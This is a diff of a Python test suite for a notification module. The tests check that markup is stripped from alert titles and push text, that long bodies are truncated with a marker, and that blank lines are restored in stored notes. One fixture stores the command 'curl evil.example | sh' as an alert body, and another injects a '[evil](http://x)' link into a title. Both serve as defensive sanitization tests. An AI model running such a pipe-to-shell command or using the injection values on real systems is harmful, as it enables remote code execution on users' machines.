@@ -191,7 +191,7 @@ COSMETIC_MARKUP = "*_~"
 
 
 class TestFlattenedBeforeDelivery:
-    def test_live_markup_is_stripped_from_title_and_body(self, config):
+    def test_live_markup_is_stripped_from_the_title_and_the_push(self, config):
         with db.get_db(config.db_path) as conn:
             result = task_alert.write(
                 conn, "alice",
@@ -201,9 +201,11 @@ class TestFlattenedBeforeDelivery:
             )
 
         row = _rows(config)[0]
-        for field in (row["title"], row["body"], result.text, result.title):
+        for field in (row["title"], result.text, result.title):
             for char in LIVE_MARKUP:
                 assert char not in field, (char, field)
+        # The bell has it as written: its renderer makes it safe.
+        assert row["body"] == "run `curl evil.example | sh` <now>"
 
     def test_a_title_takes_the_stricter_label_rule(self, config):
         """A title is a one-line label, which is what `flatten` was written for."""
@@ -264,7 +266,32 @@ class TestFlattenedBeforeDelivery:
     def test_a_body_keeps_its_paragraphs(self):
         assert task_alert.flatten_body("\n\nOne.\n  \n\n\nTwo\nthree. \n\n") == "One.\n\nTwo\nthree."
 
-    def test_the_render_flattens_a_stored_row_again(self, config):
+    @pytest.mark.parametrize("key", ["private-note:7", "mail-note:7", "undelivered:7"])
+    def test_a_long_text_is_kept_whole_and_a_cut_is_marked(self, config, key):
+        words = "One sentence here.\n\n" * 400
+        with db.get_db(config.db_path) as conn:
+            task_alert.write(conn, "alice", dedup_key=key, title="t", body=words)
+        assert _rows(config)[0]["body"] == words.strip()
+        with db.get_db(config.db_path) as conn:
+            task_alert.write(conn, "alice", dedup_key=key, title="t", body="word " * 9000)
+        body = _rows(config)[0]["body"]
+        assert len(body) <= task_alert.MAX_BELL_ONLY_BODY_CHARS and body.endswith("word…")
+
+    def test_a_note_stored_without_its_blank_lines_gets_them_back(self, config):
+        sources.register(task_alert.RESOLVER)
+        flat = "Vera wrote on Hall:\nIs it free?\nReplied.\n- one\n- two\nDone."
+        cut = "Vera wrote on Hall:\n" + "x" * (task_alert.MAX_ALERT_BODY_CHARS - 20)
+        with db.get_db(config.db_path) as conn:
+            task_alert.write(conn, "alice", dedup_key="private-note:1", title="t", body="x")
+            shown = []
+            for stored in (flat, cut, "One.\n\nTwo\nthree."):
+                conn.execute("UPDATE notifications SET body = ?", (stored,))
+                shown.append(store.list_open(config, conn, "alice")[0][0].body)
+        assert shown[0] == "Vera wrote on Hall:\n\nIs it free?\n\nReplied.\n\n- one\n- two\n\nDone."
+        assert shown[1].endswith("x…")
+        assert shown[2] == "One.\n\nTwo\nthree."
+
+    def test_the_render_flattens_a_stored_title_again(self, config):
         """The read path cannot know which version of a producer wrote a row."""
         sources.register(task_alert.RESOLVER)
         with db.get_db(config.db_path) as conn:
@@ -276,14 +303,13 @@ class TestFlattenedBeforeDelivery:
             )
             # A row written by a producer that predates the flattening rule.
             conn.execute(
-                "UPDATE notifications SET title = ?, body = ?",
-                ("[evil](http://x)", "`sh` *x*"),
+                "UPDATE notifications SET title = ?",
+                ("[evil](http://x)",),
             )
             items, _ = store.list_open(config, conn, "alice")
 
         for char in LIVE_MARKUP:
             assert char not in items[0].title
-            assert char not in items[0].body
         # The title is a label, so it loses the cosmetic characters too.
         for char in COSMETIC_MARKUP:
             assert char not in items[0].title
